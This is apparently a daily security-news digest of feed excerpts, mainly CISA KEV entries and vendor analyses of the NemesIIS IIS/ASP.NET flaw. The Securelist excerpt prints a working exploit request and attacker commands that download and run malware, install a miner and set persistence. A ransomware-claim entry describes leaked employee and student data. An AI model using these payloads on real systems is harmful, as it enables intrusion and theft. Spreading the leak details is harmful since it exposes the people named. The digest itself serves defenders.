@@ -1,0 +1,242 @@
+CYBER DAILY — 2026-12-10 14:38 UTC
+Publication window: last 24 hours (day precision for CISA KEV).
+32 entries selected. Feed excerpts, not full-article or AI analysis.
+Publication dates do not establish when an attack occurred. Research may describe older events.
+
+CVE-2026-23871: Meta Platforms WhatsApp Improper Input Validation Vulnerability
+CISA KEV | Known exploitation / catalog addition | 2026-12-09T00:00:00+00:00
+Meta Platforms WhatsApp contains an improper input validation that could have caused a target's device to reveal its IP information to an attacker if an attacker sent media from an attacker-controlled URL when a crafted Click to WhatsApp ad-reply message was rendered and displayed in a message thread. Required action: Apply mitigations in accordance with vendor instructions, ensuring compliance with CISA’s BOD 26-04 Prioritizing Security Updates Based on Risk (see URL in Notes) guidance and CISA’s “Forensics Triage Requirements” (see URL in Notes). Follow applicable BOD 26-04 guidance for cloud services or discontinue use of the product if mitigations are unavailable. Stakeholders are responsible for evaluating each asset's internet exposure and ensuring adherence to BOD 26-04 patching guidelines. Catalog addition date is not the attack date.
+CVEs: CVE-2026-23871
+Fabricante: Meta Platforms
+Producto: WhatsApp
+Acción requerida: Apply mitigations in accordance with vendor instructions, ensuring compliance with CISA’s BOD 26-04 Prioritizing Security Updates Based on Risk (see URL in Notes) guidance and CISA’s “Forensics Triage Requirements” (see URL in Notes). Follow applicable BOD 26-04 guidance for cloud services or discontinue use of the product if mitigations are unavailable. Stakeholders are responsible for evaluating each asset's internet exposure and ensuring adherence to BOD 26-04 patching guidelines.
+Fecha límite indicada por CISA: 2026-12-23
+Uso conocido en ransomware: Unknown
+Notas de CISA: https://www.whatsapp.com/security/advisories/2026 ; BOD 26-04: https://www.cisa.gov/news-events/directives/bod-26-04-prioritizing-security-updates-based-risk ; Forensics Triage Requirements: https://www.cisa.gov/news-events/directives/bod-26-04-implementation-guidance-prioritizing-security-updates-based-risk ; https://nvd.nist.gov/vuln/detail/CVE-2026-23871
+https://www.cisa.gov/known-exploited-vulnerabilities-catalog?search_api_fulltext=CVE-2026-23871
+
+CVE-2026-52910: Linux Kernel BPF Reuseport Race Condition Vulnerability
+CISA KEV | Known exploitation / catalog addition | 2026-12-09T00:00:00+00:00
+Linux Kernel contains a race condition in the BPF reuseport mechanism due to improper synchronization when a cBPF program is detached while existing readers may still access it. This condition can result in use-after-free and memory corruption. An attacker with local access may exploit the vulnerability to escalate privileges and potentially obtain root-level execution. Required action: Apply mitigations in accordance with vendor instructions, ensuring compliance with CISA’s BOD 26-04 Prioritizing Security Updates Based on Risk (see URL in Notes) guidance and CISA’s “Forensics Triage Requirements” (see URL in Notes). Follow applicable BOD 26-04 guidance for cloud services or discontinue use of the product if mitigations are unavailable. Stakeholders are responsible for evaluating each asset's internet exposure and ensuring adherence to BOD 26-04 patching guidelines. Catalog addition date is not the attack date.
+CVEs: CVE-2026-52910
+Fabricante: Linux
+Producto: Kernel
+Acción requerida: Apply mitigations in accordance with vendor instructions, ensuring compliance with CISA’s BOD 26-04 Prioritizing Security Updates Based on Risk (see URL in Notes) guidance and CISA’s “Forensics Triage Requirements” (see URL in Notes). Follow applicable BOD 26-04 guidance for cloud services or discontinue use of the product if mitigations are unavailable. Stakeholders are responsible for evaluating each asset's internet exposure and ensuring adherence to BOD 26-04 patching guidelines.
+Fecha límite indicada por CISA: 2026-12-12
+Uso conocido en ransomware: Unknown
+Notas de CISA: https://git.kernel.org/stable/c/08264d5bba0bdd3a79bc2984fee09286aba0c4eb ; BOD 26-04: https://www.cisa.gov/news-events/directives/bod-26-04-prioritizing-security-updates-based-risk ; Forensics Triage Requirements: https://www.cisa.gov/news-events/directives/bod-26-04-implementation-guidance-prioritizing-security-updates-based-risk ; https://nvd.nist.gov/vuln/detail/CVE-2026-52910
+https://www.cisa.gov/known-exploited-vulnerabilities-catalog?search_api_fulltext=CVE-2026-52910
+
+CVE-2026-142748: Microsoft .NET Framework Code Injection Vulnerability
+CISA KEV | Known exploitation / catalog addition | 2026-12-09T00:00:00+00:00
+Microsoft .NET Framework contains a code injection vulnerability in the ASP.NET dynamic compilation pipeline that allows an unauthenticated attacker to execute arbitrary code via a specially crafted HTTP request path processed by an affected application. Required action: Apply mitigations in accordance with vendor instructions, ensuring compliance with CISA’s BOD 26-04 Prioritizing Security Updates Based on Risk (see URL in Notes) guidance and CISA’s “Forensics Triage Requirements” (see URL in Notes). Follow applicable BOD 26-04 guidance for cloud services or discontinue use of the product if mitigations are unavailable. Stakeholders are responsible for evaluating each asset's internet exposure and ensuring adherence to BOD 26-04 patching guidelines. Catalog addition date is not the attack date.
+CVEs: CVE-2026-142748
+Fabricante: Microsoft
+Producto: .NET Framework
+Acción requerida: Apply mitigations in accordance with vendor instructions, ensuring compliance with CISA’s BOD 26-04 Prioritizing Security Updates Based on Risk (see URL in Notes) guidance and CISA’s “Forensics Triage Requirements” (see URL in Notes). Follow applicable BOD 26-04 guidance for cloud services or discontinue use of the product if mitigations are unavailable. Stakeholders are responsible for evaluating each asset's internet exposure and ensuring adherence to BOD 26-04 patching guidelines.
+Fecha límite indicada por CISA: 2026-12-12
+Uso conocido en ransomware: Unknown
+Notas de CISA: https://msrc.microsoft.com/update-guide/vulnerability/CVE-2026-142748 ; BOD 26-04: https://www.cisa.gov/news-events/directives/bod-26-04-prioritizing-security-updates-based-risk ; Forensics Triage Requirements: https://www.cisa.gov/news-events/directives/bod-26-04-implementation-guidance-prioritizing-security-updates-based-risk ; https://nvd.nist.gov/vuln/detail/CVE-2026-142748
+https://www.cisa.gov/known-exploited-vulnerabilities-catalog?search_api_fulltext=CVE-2026-142748
+
+CVE-2026-145717: F5 BIG-IP APM Improper Neutralization of Directives in Dynamically Evaluated Code ('Eval Injection') Vulnerability
+CISA KEV | Known exploitation / catalog addition | 2026-12-09T00:00:00+00:00
+F5 BIG-IP Access Policy Manager (APM) contains an improper neutralization of directives in dynamically evaluated code vulnerability when APM is provisioned and a Virtual Desktop Infrastructure (VDI) profile is configured. An unauthenticated remote attacker can send crafted requests that cause the Traffic Management Microkernel (TMM) to execute attacker-supplied code. Required action: Apply mitigations in accordance with vendor instructions, ensuring compliance with CISA’s BOD 26-04 Prioritizing Security Updates Based on Risk (see URL in Notes) guidance and CISA’s “Forensics Triage Requirements” (see URL in Notes). Follow applicable BOD 26-04 guidance for cloud services or discontinue use of the product if mitigations are unavailable. Stakeholders are responsible for evaluating each asset's internet exposure and ensuring adherence to BOD 26-04 patching guidelines. Catalog addition date is not the attack date.
+CVEs: CVE-2026-145717
+Fabricante: F5
+Producto: BIG-IP APM
+Acción requerida: Apply mitigations in accordance with vendor instructions, ensuring compliance with CISA’s BOD 26-04 Prioritizing Security Updates Based on Risk (see URL in Notes) guidance and CISA’s “Forensics Triage Requirements” (see URL in Notes). Follow applicable BOD 26-04 guidance for cloud services or discontinue use of the product if mitigations are unavailable. Stakeholders are responsible for evaluating each asset's internet exposure and ensuring adherence to BOD 26-04 patching guidelines.
+Fecha límite indicada por CISA: 2026-12-12
+Uso conocido en ransomware: Unknown
+Notas de CISA: https://my.f5.com/manage/s/article/K000163963 ; BOD 26-04: https://www.cisa.gov/news-events/directives/bod-26-04-prioritizing-security-updates-based-risk ; Forensics Triage Requirements: https://www.cisa.gov/news-events/directives/bod-26-04-implementation-guidance-prioritizing-security-updates-based-risk ; https://nvd.nist.gov/vuln/detail/CVE-2026-145717
+https://www.cisa.gov/known-exploited-vulnerabilities-catalog?search_api_fulltext=CVE-2026-145717
+
+CVE-2026-144435: F5 AI Guardrails and Red Team Server-Side Request Forgery Vulnerability
+CISA KEV | Known exploitation / catalog addition | 2026-12-09T00:00:00+00:00
+F5 AI Guardrails and F5 AI Red Team contains a server-side request forgery vulnerability. When configured with the non-default CAI_MODERATOR_ALLOW_WORKFLOW_PRIVATE_URL setting enabled, an authenticated attacker with high-level administrative access may cause the affected system to send HTTP requests to services on the local network. Required action: Apply mitigations in accordance with vendor instructions, ensuring compliance with CISA’s BOD 26-04 Prioritizing Security Updates Based on Risk (see URL in Notes) guidance and CISA’s “Forensics Triage Requirements” (see URL in Notes). Follow applicable BOD 26-04 guidance for cloud services or discontinue use of the product if mitigations are unavailable. Stakeholders are responsible for evaluating each asset's internet exposure and ensuring adherence to BOD 26-04 patching guidelines. Catalog addition date is not the attack date.
+CVEs: CVE-2026-144435
+Fabricante: F5
+Producto: AI Guardrails and Red Team
+Acción requerida: Apply mitigations in accordance with vendor instructions, ensuring compliance with CISA’s BOD 26-04 Prioritizing Security Updates Based on Risk (see URL in Notes) guidance and CISA’s “Forensics Triage Requirements” (see URL in Notes). Follow applicable BOD 26-04 guidance for cloud services or discontinue use of the product if mitigations are unavailable. Stakeholders are responsible for evaluating each asset's internet exposure and ensuring adherence to BOD 26-04 patching guidelines.
+Fecha límite indicada por CISA: 2026-12-23
+Uso conocido en ransomware: Unknown
+Notas de CISA: https://my.f5.com/manage/s/article/K000163962 ; BOD 26-04: https://www.cisa.gov/news-events/directives/bod-26-04-prioritizing-security-updates-based-risk ; Forensics Triage Requirements: https://www.cisa.gov/news-events/directives/bod-26-04-implementation-guidance-prioritizing-security-updates-based-risk ; https://nvd.nist.gov/vuln/detail/CVE-2026-144435
+https://www.cisa.gov/known-exploited-vulnerabilities-catalog?search_api_fulltext=CVE-2026-144435
+
+ISC Stormcast For Thursday, December 10th, 2026 https://isc.sans.edu/podcastdetail/10212, (Thu, Dec 10th)
+SANS Internet Storm Center | Research / advisory | 2026-12-10T10:35:11+00:00
+No feed summary supplied. Open the original source for details.
+CVEs: Not stated in feed
+https://isc.sans.edu/diary/rss/33598
+
+NemesIIS - patch your Microsoft IIS servers immediately, (Wed, Dec 9th)
+SANS Internet Storm Center | Research / advisory | 2026-12-09T18:20:17+00:00
+EDIT: since the full RCE exploit is out, and this can be easily made wormable, we are raising Infocon to YELLOW.
+CVEs: Not stated in feed
+https://isc.sans.edu/diary/rss/33592
+
+Threat Hunting With Cloudflare's GraphQL Analytics API, (Wed, Dec 9th)
+SANS Internet Storm Center | Research / advisory | 2026-12-09T18:12:08+00:00
+How can you know if you are being targeted with attacks like NemesIIS if you have a CloudFlare Web Application Firewall (WAF)?
+CVEs: Not stated in feed
+https://isc.sans.edu/diary/rss/33594
+
+CVE-2026-142748 (NemesIIS) and CVE-2026-145705 (IIS2Bleed)
+Cisco Talos | Research / advisory | 2026-12-10T00:22:19+00:00
+Cisco Talos is tracking two of the vulnerabilities that were disclosed and patched by Microsoft on December 8 th 2026. CVE-2026-142748 , dubbed “NemesIIS” is a critical pre-authentication remote code execution (RCE) flaw in ASP.NET on .NET Framework, and CVE-2026-145705 dubbed “IIS2Bleed", is an unauthenticated information disclosure and denial-of-service flaw in HTTP.sys. However, sensitive information disclosed may be used for unauthorized code execution. Overview Microsoft disclosed these vulnerabilities on Dec. 8 th 2026, shortly after publication reports of Proof of Concept (PoC) code had emerged for CVE-2026-142748 (NemesIIS). Reports of active exploitation followed quickly. Users are encouraged to install the available patches immediately to mitigate any ongoing activity. Alternatively, Microsoft has provided some mitigation guidance via Azure WAF for specific environments. Organizations should prioritize internet-facing IIS servers, install applicable updates, and investigate potentially affected systems for signs of compromise. Details of CVE-2026-142748 NemesIIS (CVSS v3.1 score of 9.8) is a critical code-injection vulnerability in ASP.NET’s dynamic compilation pipeline. An unauthenticated attacker can send a crafted HTTP request to an affected application and execute code with the permissions of its web application pool. The flaw affects the platform rather than one specific application; third-party applications and frameworks that use the affected runtime compilation pipeline may also be exposed. .NET Core and .NET 5 or later are not affected. Details of CVE-2026-145705 IIS2Bleed is an out-of-bounds read in HTTP.sys, the Windows driver that handles HTTP traffic. Microsoft rates the vulnerability as an information disclosure flaw with a CVSS v3.1 score of 7.5. Crafted multipart byte-range requests over HTTP/2 or HTTP/3 can cause HTTP.sys to return memory beyond the requested file. A request can also trigger a system crash. Because HTTP.sys is used by more than IIS, other Windows services that serve HTTP/2 or HTTP/3 may also be affected. Impact NemesIIS can give an unauthenticated attacker code execution in the context of the affected application pool. The potential exposure includes ASP.NET-based services and portals such as Exchange, SharePoint, RD Web Access, WSUS, and Citrix portals when running on affected configurations and reachable by an attacker. The consequences of successful exploitation depend in part on the application pool’s privileges. IIS2Bleed, rated Important in Microsoft’s disclosure, could allow an attacker to view heap memory from a privileged process running on the server. Leaked memory may expose artifacts such as machineKey which can then be used to execute code as the application pool . Observed exploitation Microsoft’s December 8 advisory stated that exploitation of NemesIIS (CVE-2026-142748) had not been detected at the time of publication, while assessing exploitation as “More Likely.” By December 9, security firms were reporting exploitation attempts and activity in the wild. Huntress observed crafted requests that executed commands on IIS servers. Rapid7 separately reported reconnaissance commands, efforts to collect ASP.NET machine keys and, in some environments, Cobalt Strike deployment. Microsoft’s advisory on IIS2Bleed (CVE-2026-145705) marked the vulnerability as not exploited at publication and assessed exploitation as “Less Likely.” Talos has not observed in-the-wild exploitation of this vulnerability yet. Recommendations and guidance Talos recommends that organizations: Install both applicable updates. Apply Microsoft’s .NET Framework security update for NemesIIS and the Windows security update for IIS2Bleed. Match each update to the operating system and installed .NET Framework version, restart as directed, and apply vendor updates for third-party ASP.NET applications where applicable. The two updates address different components; installing one does not fix the other. Prioritize internet-facing IIS servers and portals. Review systems running older ASP.NET applications and services and verify whether IIS or HTTP.sys is enabled on systems that do not appear to host a public website. Use temporary mitigations only while applying updates. For NemesIIS, restrict direct internet access where possible and consider available WAF rules for known exploit patterns; these rules may not cover variants. For IIS2Bleed, CERT-EU advises that disabling HTTP/2 and HTTP/3 in HTTP.sys is the measure that stops both the over-read and the crash. Hunt for both vulnerabilities. For NemesIIS, review IIS logs for unusual long paths, encoded Unicode quotation marks or line separators, traversal-like segments, and paths leading to “Windows/WinSxS/.../default.aspx”. On endpoints, investigate unexpected w3wp.exe child processes, particularly vbc.exe, cmd.exe, whoami.exe or HOSTNAME.EXE. For IIS2Bleed , review logs for 404 responses to 8.3 short names such as WEB~1.CON , followed by 206 partial-content responses from the same client. At a TLS-terminating proxy, look for multipart 206 responses whose Content-Range end value is lower than the start value; repeated HTTP.sys bugcheck 0x3B crashes may also be a lead. These patterns can produce false positives and should be correlated with endpoint evidence. Investigate before rotating secrets. Look for web shells, unexpected files and processes, and other signs of compromise. If exposure to IIS2Bleed cannot be ruled out, rotate ASP.NET machine keys and secrets stored in or accessible through web.config, including connection-string passwords, after patching. If there are signs of code execution, treat the host as compromised; key rotation alone is not sufficient. Coverage The following SNORT® SIDs cover these vulnerabilities: Snort2: 67595, 67594, 67593 Snort3: 301788, 301787, 301786, 67594, 67593 Splunk customers can refer to Splunk’s ES Content Updates (ESCU) pre-packaged security content for detections against high-profile vulnerabilities. Existing detections from Splunk cover suspicious indicators and post-exploitation scenarios such as arbitrary command execution or processes and web or application servers spawning shells .
+CVEs: CVE-2026-142748, CVE-2026-145705
+https://blog.talosintelligence.com/cve-2026-142748-nemesiis-exploitation/
+
+NemesIIS: Critical Unauthenticated Vulnerability in Microsoft IIS ASP.NET Actively Exploited
+Unit 42 | Research / advisory | 2026-12-09T22:30:29+00:00
+Analysis of CVE-2026-142748 (NemesIIS), a critical unauthenticated RCE flaw in Microsoft IIS .NET Framework. Read the analysis and patching guidance. The post NemesIIS: Critical Unauthenticated Vulnerability in Microsoft IIS ASP.NET Actively Exploited appeared first on Unit 42 .
+CVEs: CVE-2026-142748
+https://unit42.paloaltonetworks.com/nemesiis-cve-2026-142748/
+
+How Agentic AI Is Changing the Healthcare Cyberthreat Landscape
+Unit 42 | Research / advisory | 2026-12-09T17:40:58+00:00
+Adversaries use agentic AI to target healthcare at machine speed. Learn how to defend clinical AI, protect patient data and close the defensive window. The post How Agentic AI Is Changing the Healthcare Cyberthreat Landscape appeared first on Unit 42 .
+CVEs: Not stated in feed
+https://unit42.paloaltonetworks.com/agentic-ai-healthcare-landscape/
+
+Critical RCE vulnerability in Microsoft IIS ASP.NET (CVE-2026-142748)
+Securelist | Research / advisory | 2026-12-10T14:00:31+00:00
+Overview On December 8, 2026, as part of its monthly security update release, Microsoft patched a critical vulnerability , CVE-2026-142748 (CVSS 9.8), dubbed NemesIIS. It allows a remote, unauthenticated attacker to execute arbitrary code on a target server in the context of the IIS worker process ( w3wp.exe ) using a single specially crafted HTTP request. Exploitation requires no user interaction. The vulnerability affects IIS 8.0, 8.5, and 10.0 with ASP.NET enabled on Windows Server 2012, 2012 R2, 2016, 2019, 2022, and 2025. According to Microsoft’s advisory, security updates were released for .NET Framework 3.5 and versions 4.6.2–4.8.1. Windows Server 2012 and 2012 R2 are also vulnerable, but at the time of publication, fixes for those operating systems are not listed among the released updates. The issue does not affect ASP.NET Core or IIS servers where the vulnerable .NET Framework-based ASP.NET component is disabled. Technical details were initially withheld due to the vulnerability’s severity and the widespread use of IIS. By December 9, however, proof-of-concept (PoC) exploits had appeared publicly alongside reports of in-the-wild exploitation. That same day, the researchers who discovered the flaw published a detailed technical write-up . NemesIIS stems from a chain of logic flaws in file path handling, cookieless session management, and dynamic ASP.NET page compilation. Chaining these flaws lets an attacker bypass input validation and inject arbitrary VB.NET code into the source code generated by ASP.NET, which is then compiled and executed server-side. The vulnerability is tracked as CWE-94 (Improper Control of Generation of Code). What makes NemesIIS stand out is that exploitation requires neither a specific web application nor a custom IIS configuration. It works against a default web server setup as long as ASP.NET is enabled—meaning servers with no custom ASP.NET applications deployed may still be exposed. Attack mechanism We are now seeing the full exploitation chain in action. The attack unfolds in several steps. First, the attacker crafts an HTTP request: GET /(X(A))/:%E2%80%9D,1)%E2%80%A8%23If%20P=0%E2%80%A8End%20Sub%E2%80%A8Shared%20Sub%20New%E2%80%A8Dim%20r=HttpContext.Current.Response%E2%80%A8r.Headers(%E2%80%9CX-Marker%E2%80%9D)=%E2%80%E2%80%9D%E2%80%A8r.End%E2%80%A8End%20Sub%E2%80%A8Sub%20R(__ctrl)%E2%80%A8%23Const%20P=1%E2%80%A8%23EndIf%E2%80%A8'/.../.../.../.../.../.../.../.../Windows/WinSxS/x86_netfx4-aspnet_webadmin_b03f5f7f11d50a3a_4.0.15920.100_none_e600092153a1f37b/default.aspx/ssssssssssssssssssssssssssssssssssssssssss/..?\..\..\..\..\..\..\..\..\..\..\..\..\..\..?x HTTP/1.1 Host: [REDACTED] This request is handled on the target server in the context of the IIS worker process (w3wp.exe), after which ASP.NET’s dynamic compilation engine generates temporary VB.NET source code for the .aspx page, with attacker-controlled code injected during generation. #ExternalSource("C:\inetpub\wwwroot\:",1) #If P=0 End Sub Shared Sub New Dim r=HttpContext.Current.Response r.Headers("X-LB")="_" r.End End Sub Sub R(__ctrl) #Const P=1 #EndIf 'd9ffb666\...\...\...\...\...\...\...\...\Windows\WinSxS\amd64_netfx4-aspnet_webadmin_b03f5f7f11d50a3a_4.0.14305.0_none_b50de10ff887351c\default.aspx",1) Me.InitializeCulture #End ExternalSource Dim __parser As System.Web.UI.IParserAccessor = CType(__ctrl,System.Web.UI.IParserAccessor) #ExternalSource("C:\inetpub\wwwroot\:",1) #If P=0 End Sub Shared Sub New Dim r=HttpContext.Current.Response r.Headers("X-LB")="_" r.End End Sub Sub R(__ctrl) #Const P=1 #EndIf 'd9ffb666\...\...\...\...\...\...\...\...\Windows\WinSxS\amd64_netfx4-aspnet_webadmin_b03f5f7f11d50a3a_4.0.14305.0_none_b50de10ff887351c\default.aspx",1) __parser.AddParsedSubObject(New System.Web.UI.LiteralControl("DCH\u0001¡"&Global.Microsoft.VisualBasic.ChrW(0)&"€="&Global.Microsoft.VisualBasic.ChrW(0)&Global.Microsoft.VisualBasic.ChrW(0)&"\u0004"&Global.Microsoft.VisualBasic.ChrW(0))) #End ExternalSource End Sub Next, a child vbc.exe compiler process is launched to build an App_Web_*.dll library in the Temporary ASP.NET Files directory, and the IIS worker process loads and executes the resulting assembly in its memory. A certutil command is then executed from the main IIS process to download and run the attackers’ malware. "$system32\cmd.exe",""cmd" /c (certutil.exe -urlcache -split -f "hxxp://132.243.175.158:8008/FinalNimAgent.exe" "$temp\iis2.exe" && start "$temp\iis2.exe") > %TEMP%\o 2> %TEMP%\e & echo NEMESIIS-END>>%TEMP%\o" In another case, exploiting the vulnerability launched the following command, which downloads a PowerShell script from the remote server 45.39.198[.]18: $b=New-Object Net.WebClient; b.Proxy=null; $u='hxxp://45.39.198[.]18:8081/install.ps1'; t=[Text.Encoding]::UTF8.GetString(b.DownloadData($u)); & ([scriptblock]::Create($t)) The script is designed to install the XMRig miner, which is downloaded from the same server and saved in the %ProgramData%\.k-* directory under a name matching the pattern w[0-9a-f]{4}.exe . After generating the c.json configuration file, the script attempts to launch the miner via WMI using the Win32_Process .Create method: Invoke-CimMethod -ClassName Win32_Process -MethodName Create This launch method reduces the miner’s dependence on the IIS worker process (w3wp.exe) lifecycle. For persistence, the script also attempts to create a scheduled task masquerading as a Microsoft Edge update task: schtasks.exe /create /f /tn $taskName /tr $runCmd /sc minute /mo 5 To remediate CVE-2026-142748, install the latest Microsoft security updates for all affected .NET Framework versions (see the Microsoft MSRC advisory for CVE-2026-142748 ). After applying the update, restart the affected services and applications. Organizations should also proactively check their infrastructure for signs of post-exploitation activity. If anything looks suspicious, rotate secrets and conduct in-depth threat hunting. As a temporary workaround against NemesIIS, disable legacy path normalization (Legacy Path Handling). This option is available on servers running .NET Framework 4.6.2 or later. In web.config, set httpRuntime targetFramework to a .NET Framework version of at least 4.6.2 (for example, 4.8, if installed on the server), and make sure Switch.System.IO.UseLegacyPathHandling is not set to true. These changes disrupt the known NemesIIS exploitation chain, but they do not fix the underlying vulnerability or replace installing security updates. Detection by Kaspersky solutions Kaspersky solutions effectively detect the described malicious activity across different stages of the attack. Below are possible detection scenarios. On endpoints, NemesIIS exploitation is detected behaviorally by Kaspersky endpoint solutions with the following verdicts: PDM:Exploit.Win32.Generic In network traffic, NemesIIS exploitation is detected by the following Kaspersky products: Kaspersky Anti Targeted Attack (KATA) with the NDR module and Kaspersky NGFW . These solutions detect this activity with the following verdicts: CVE-2026-142748.HTTP.C&C PathTraversal.HTTP.C&C Mirai.HTTP.C&C WebShell.HTTP.C&C WebShell.HTTP.C&C PathTraversal.HTTP.C&C Whoami.HTTP.C&C CVE-2024-38475.HTTP.C&C WebShell.HTTP.C&C CVE-2026-41948.HTTP.C&C Detection of NemesIIS exploitation by Kaspersky Anti Targeted Attack (KATA) Our Kaspersky Vulnerability Management solution detects vulnerable software versions using its Vulnerability Assessment component . Kaspersky Managed Detection and Response detects the described attack by monitoring the following activity: Suspicious child processes spawned by web server host processes (in this case, w3wp.exe ). Command-shell activity using concatenation characters and the echo operator. Environment discovery (whoami, hostname, etc.) originating from w3wp.exe . Payload downloads via LOLBins (powershell, certutil, curl) originating from w3wp.exe. Attempts to establish reverse shells. This behavior leaves distinct artifacts that allow Kaspersky Endpoint Detection and Response Expert to alert users promptly to anomalous activity in their infrastructure: 1. The w3wp.exe web server process spawning script interpreters, a command shell, or other suspicious processes is detected by the creating_windows_shell_from_a_web_servers_process . 2. An exploitation attempt is detected by the exploit_detected_windows rule , which triggers on events logged by the Endpoint Protection (EPP) module. The Kaspersky SIEM detects behavior indicative of NemesIIS exploitation. The following rules are available in the product repository: R300_04_Windows shell started by a web application R427_01_Suspicious file download via certutil tool R220_02_Collection of user account information using standard Windows tools
+CVEs: CVE-2024-38475, CVE-2026-142748, CVE-2026-41948
+https://securelist.com/tr/cve-2026-142748-nemesiis/122238/
+
+Nestlé confirms cyberattack impacting customer, partner data
+BleepingComputer | Research / advisory | 2026-12-10T14:04:41+00:00
+Nestlé has confirmed that attackers breached its systems and accessed information belonging to employees, consumers, and business partners. [...]
+CVEs: Not stated in feed
+https://www.bleepingcomputer.com/news/security/nestl-confirms-cyberattack-impacting-customer-partner-data/
+
+ChatGPT web and Codex are experiencing outages, OpenAI is rolling out a fix
+BleepingComputer | Research / advisory | 2026-12-10T12:15:11+00:00
+ChatGPT is experiencing elevated errors on the web, with users reporting difficulties loading conversations, accessing Projects, GPTs, and other features. OpenAI has also confirmed problems affecting Codex Web. [...]
+CVEs: Not stated in feed
+https://www.bleepingcomputer.com/news/artificial-intelligence/chatgpt-web-and-codex-are-experiencing-outages-openai-is-rolling-out-a-fix/
+
+Microsoft fixes printing issues triggered by security updates
+BleepingComputer | Research / advisory | 2026-12-10T10:52:26+00:00
+Microsoft has fixed a known issue that breaks printing for documents with complex formatting after installing the November 2026 Windows security updates. [...]
+CVEs: Not stated in feed
+https://www.bleepingcomputer.com/news/microsoft/microsoft-fixes-printing-issues-caused-by-november-windows-security-updates/
+
+Cisco warns of new Secure Email Gateway zero-day exploited in attacks
+BleepingComputer | Research / advisory | 2026-12-10T09:44:22+00:00
+Cisco warned customers to patch an actively exploited AsyncOS zero-day flaw that lets attackers gain root-level command execution on Secure Email Gateways. [...]
+CVEs: Not stated in feed
+https://www.bleepingcomputer.com/news/security/cisco-warns-of-new-secure-email-gateway-zero-day-exploited-in-attacks/
+
+Microsoft confirms Bluetooth issues after December Windows updates
+BleepingComputer | Research / advisory | 2026-12-10T08:40:20+00:00
+Microsoft has confirmed that this month's Windows 11 KB5135566 security update is causing Bluetooth issues that prevent users from making calls using hands-free devices. [...]
+CVEs: Not stated in feed
+https://www.bleepingcomputer.com/news/microsoft/microsoft-confirms-bluetooth-calling-issues-after-december-updates/
+
+Linux Kernel Flaw Targeted in LLM-Assisted Attacks Added to CISA KEV
+SecurityWeek | Research / advisory | 2026-12-10T14:28:05+00:00
+The race condition flaw, tracked as CVE-2026-52910, could lead to arbitrary code execution with root privileges. The post Linux Kernel Flaw Targeted in LLM-Assisted Attacks Added to CISA KEV appeared first on SecurityWeek .
+CVEs: CVE-2026-52910
+https://www.securityweek.com/linux-kernel-flaw-targeted-in-llm-assisted-attacks-added-to-cisa-kev/
+
+Nestle Confirms Hackers Accessed Employee and Consumer Data
+SecurityWeek | Research / advisory | 2026-12-10T13:25:16+00:00
+The food and beverage giant is notifying affected individuals and authorities after confirming unauthorized access to company data. The post Nestle Confirms Hackers Accessed Employee and Consumer Data appeared first on SecurityWeek .
+CVEs: Not stated in feed
+https://www.securityweek.com/nestle-confirms-hackers-accessed-employee-and-consumer-data/
+
+AI Attacks Hit at Least 17 States’ Unemployment Systems and 7 Take Portals Offline, AP Source Says
+SecurityWeek | Research / advisory | 2026-12-10T12:29:25+00:00
+The outages follow several high-profile cyberattacks that appeared to involve artificial intelligence tools, which have grown dramatically in capability. The post AI Attacks Hit at Least 17 States’ Unemployment Systems and 7 Take Portals Offline, AP Source Says appeared first on SecurityWeek .
+CVEs: Not stated in feed
+https://www.securityweek.com/ai-attacks-hit-at-least-17-states-unemployment-systems-and-7-take-portals-offline-ap-source-says/
+
+10th Known ICS Malware ‘Turntag’ Hit Hundreds of PLCs
+SecurityWeek | Research / advisory | 2026-12-10T12:14:25+00:00
+The newly documented Turntag malware was used in a campaign that targeted over 2,000 industrial controllers worldwide. The post 10th Known ICS Malware ‘Turntag’ Hit Hundreds of PLCs appeared first on SecurityWeek .
+CVEs: Not stated in feed
+https://www.securityweek.com/10th-known-ics-malware-turntag-hit-hundreds-of-plcs/
+
+Fortinet Warns of Exploited FortiManager Vulnerability
+SecurityWeek | Research / advisory | 2026-12-10T11:32:54+00:00
+Tracked as CVE-2026-147577, the critical-severity improper authentication flaw can be exploited via crafted HTTP or HTTPS requests. The post Fortinet Warns of Exploited FortiManager Vulnerability appeared first on SecurityWeek .
+CVEs: CVE-2026-147577
+https://www.securityweek.com/fortinet-warns-of-exploited-fortimanager-vulnerability/
+
+Global Aviation Training Services (ATS) Limited By aurora
+RansomLook | Ransomware claim / observation | 2026-12-10T14:15:41+00:00
+Global Aviation Training Services (ATS) Limited ("Global ATS", company no. 07596473) — a UK air-traffic-control training organisation founded in 2001, headquartered at Hangar 35, Gloucestershire Airport, Staverton, Cheltenham GL51 6SR, with delivery facilities at Gloucestershire College (GlosCol). The UK's only privately-owned, UK CAA-approved Initial Training Organisation (ITO) and ASIC Premier-accredited college, it trains UK and international controllers for customers in over 35 countries, with its largest relationship a four-year NATS training framework secured in 2024. Employee personal data: a 180-row 2015 employee master spreadsheet (name, job title, date of birth, National Insurance number, home address, nationality, tax code — e.g. a CIS Manager with NI number and Wiltshire home address), monthly payroll PDFs and journals from 2019 through February 2026, 95 instructor CVs with scanned CAA licences, full HR files, NEST pension records, a 220 MB former-employee Outlook mailbox (M Skene), and welfare appraisals for named staff across 13 home-folder captures. Student-welfare and immigration data: tenancy and deposit agreements with home addresses for student houses (12 Sandford Road East, 3 Sotherby Drive, 3 Trinity Gardens, Cheltenham), host-family guides and gas-safety records, safeguarding and Prevent policies, one-to-one welfare appraisals, a candidate CV, Tier 4 sponsorship and UK Border Agency correspondence, and a staff passport scan. Secrets and infrastructure: a plaintext 20-character IT password (temppw.txt), the Xibo digital-signage CMS deployment with its MySQL database password in config.env, an OLE2-encrypted company-wide password store ("Encrypted password.xlsx"), the encrypted Veeam configuration backup of the backup server, obfuscated Troy 9808 voice-switch passwords in eight dated simulator configuration snapshots, 138 Microsoft volume licence keys, and internal CA certificates for astac-server01. Commercial and financial material: the signed FYE-May-2025 statutory accounts, monthly management accounts to January 2025, monthly bank statements (NatWest main/reserve/liquidity, Lloyds, EUR and USD accounts), Lloyds loan settlement letter (£243,342.27, repaid 02/12/2024), M&A due-diligence data rooms (Quadrant/Micro Nav 2019, White Cloud 2016, Air Partner), a NATS-confidential-marked spreadsheet from March 2024, NATS contract and pricing folders, Adacel BEST simulator exercise databases and 3D airport models for UK and customer airports, and the internal Indra-acquisition announcement deck naming the NATS four-year contract. Ransomware group claim; not independently verified. The observation/publication date is not the attack date.
+CVEs: Not stated in feed
+https://www.ransomlook.io//group/aurora
+
+Pacific Capital By qilin
+RansomLook | Ransomware claim / observation | 2026-12-10T13:18:56+00:00
